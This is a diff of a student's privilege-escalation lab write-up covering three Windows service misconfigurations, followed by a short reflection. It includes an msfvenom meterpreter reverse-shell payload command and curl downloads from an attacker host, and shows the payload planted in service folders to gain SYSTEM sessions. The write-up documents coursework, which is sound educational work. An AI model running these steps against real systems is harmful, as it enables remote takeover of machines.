@@ -187,19 +187,111 @@ Run:
 ## Vulnerability 1: AlwaysInstallElevated
 * Ensure that registry keys are set on Windows: 
    * `Get-ItemProperty "HKLM:\SOFTWARE\Policies\Microsoft\Windows\Installer" -Name AlwaysInstallElevated`
-   * `Get-ItemProperty "HKCU:\SOFTWARE\Policies\Microsoft\Windows\Installer" -Name AlwaysInstallElevated`
+   * `Get-ItemProperty "HKCU\SOFTWARE\Policies\Microsoft\Windows\Installer" -Name AlwaysInstallElevated`
+
+* **KALI MACHINE**: start rat and listening port up
+   * `python3 -m http.server 8000`
+
+***
+<img width="460" height="80" alt="image" src="https://github.com/user-attachments/assets/a6f984f0-833e-46f8-a33d-073b80504ed0" />
+
+***
+
+* **WINDOWS MACHINE**: Curl the elevate.msi package to your windows machine and execute
+   * `curl "http://10.0.17.49:8000/elevate.msi -o elevate.msi`
+   * `.\elevate.msi`
+***
+<img width="476" height="32" alt="image" src="https://github.com/user-attachments/assets/411ccb73-f08a-4aa5-a8e5-e999303ac63a" />
+
+***
+
+* **KALI MACHINE**: Review your jobs and sessions on the MSF: 
+   * type enter to write your command. 
+   * `jobs` will show you your current vulnerabilities. 
+***
+<img width="362" height="131" alt="image" src="https://github.com/user-attachments/assets/5423f52d-4c11-4259-b963-0fb3774b603d" />
+
+***
+   * `sessions` will show your active sessions
+   * We know that it worked because under information we are running with SYSTEM priviledges.
+
+***
+<img width="644" height="127" alt="image" src="https://github.com/user-attachments/assets/68aa17a0-d802-4207-8032-35f14b718fa9" />
+
+***
+
+## Vulnerability 2: Vulnerable.exe
+* **KALI MACHINE**: Create your vulnerable.exe file and start up your server again. 
+   * `msfvenom -p windows/meterpreter/reverse_tcp LHOST=10.0.17.49 LPORT=4444 -f exe-service > Vulnerable.exe`
+   * `python3 -m http.server 8000`
 
 
-## Vulnerability 2: 
+***
+<img width="698" height="101" alt="image" src="https://github.com/user-attachments/assets/a9074ed8-5613-4821-b586-81ca41cf24bf" />
+
+***
+<img width="469" height="110" alt="image" src="https://github.com/user-attachments/assets/40a8c402-185c-47e1-902f-c8094d14d345" />
+
+***
+
+* **WINDOWS MACHINE**: CD to your vulnerable service folder and curl vulnerable.exe into that folder
+   * `cd "C:\Program Files\Vulnerable Service"`
+   * `curl "http://10.0.17.49:8000/Vulnerable.exe -o Vulnerable.exe`
+   * Check that it is there with `dir`
+   * Open Windows Services and scroll to Vulnerable Service, right click, and select start
 
 
-## Vulnerability 3: 
+***
+<img width="601" height="158" alt="image" src="https://github.com/user-attachments/assets/7a174658-d513-4f2b-abc6-1f9f305e106d" />
+
+***
+<img width="676" height="498" alt="image" src="https://github.com/user-attachments/assets/c311c35d-02df-4bcb-92b7-98d494362912" />
+
+***
+
+* **KALI MACHINE**: 
+   * Check `jobs` and `sessions` to see if it worked.
+
+***
+<img width="637" height="311" alt="image" src="https://github.com/user-attachments/assets/afc45b34-d88f-43b5-b23c-164517b2a7ea" />
+
+***
+
+## Vulnerability 3: missing.exe
+* **WINDOWS MACHINE**: cd to your missing folder, curl vulnerable.exe into the folder, change the name to missing.exe
+   * `cd "C:\Program Files\Missing App"`
+   * `curl "http://10.0.17.49:8000/Vulnerable.exe -o Vulnerable.exe`
+   * `mv .\Vulnerable.exe .\missing.exe`
+   * `dir`
+
+***
+<img width="553" height="310" alt="image" src="https://github.com/user-attachments/assets/756b6227-cdbd-4114-b0e1-ad1af6adafef" />
+
+***
+
+* **KALI MACHINE**: Start your server up
+   * `python3 -m http.server 8000`
+
+
+* **WINDOWS MACHINE**: Go back to Windows Services and start up missing service
+  
+***
+<img width="582" height="328" alt="image" src="https://github.com/user-attachments/assets/24cd9929-ae34-4eb9-9821-b9d9bde5bd23" />
+
+***
+
+* **KALI MACHINE**: Check Sessions and Jobs: 
+***
+<img width="647" height="364" alt="image" src="https://github.com/user-attachments/assets/8725d23f-d59b-4df0-9a78-d764ecb3fdd2" />
+
+***
+
 
 # Reflection: 
 1. What did you like the most about this assignment?
-   * ..
+   * I really enjoyed doing the exploits once I got the hang of things. It is so horrifying how easy it was to exploit once I understood how. 
 2. What did you like the least about this assignment?
-   * ..
+   * I felt as though the instructions were a little bit unclear in places, and there was a lot of different moving parts happening. This left me a little bit confused and unsure where to move on. 
 
 
 
